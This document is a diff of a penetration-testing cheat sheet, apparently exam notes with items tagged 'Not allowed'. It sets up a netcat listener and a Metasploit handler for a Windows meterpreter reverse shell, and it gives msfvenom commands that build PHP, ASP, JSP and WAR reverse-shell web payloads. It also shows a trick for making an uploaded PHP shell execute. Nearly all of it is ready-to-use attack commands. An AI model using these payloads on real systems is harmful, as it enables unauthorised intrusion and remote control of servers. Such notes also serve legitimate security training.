@@ -1,17 +1,24 @@
 ## Create shell listener FIRST
 * nc -nlvp 4444
-* OR [WORKED] use this https://blog.rapid7.com/2009/12/28/exploiting-microsoft-iis-with-metasploit
+* OR (Not allowed - WORKED) use this https://blog.rapid7.com/2009/12/28/exploiting-microsoft-iis-with-metasploit
+`$ msfconsole`
+`msf> use exploit/multi/handler`
+`msf (handler) > set PAYLOAD windows/meterpreter/reverse_tcp`
+`msf (handler) > set LHOST 1.2.3.4`
+`msf (handler) > set LPORT 8443`
+`msf (handler) > set ExitOnSession false`
+`msf (handler) > exploit -j`
 
 ## Create web payloads
 * Common webshell in Kali: /usr/share/webshells
 * Ref: https://www.offensive-security.com/metasploit-unleashed/msfvenom/
 * msfvenom -a x86 --platform Windows ...
 * PHP: `msfvenom -p php/reverse_php LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php`
-* PHP 2: `msfvenom -p php/meterpreter_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php`
+* (Not allowed) PHP 2: `msfvenom -p php/meterpreter_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php`
 > * Then we need to add the <?php at the first line of the file so that it will execute as a PHP webpage:
 > * `cat shell.php | pbcopy && echo '<?php ' | tr -d 'n' > shell.php && pbpaste >> shell.php`
 
-* ASP: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f asp > shell.asp`
+* (Not allowed) ASP: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f asp > shell.asp`
 * JSP: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.jsp`
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f war > shell.war`
 
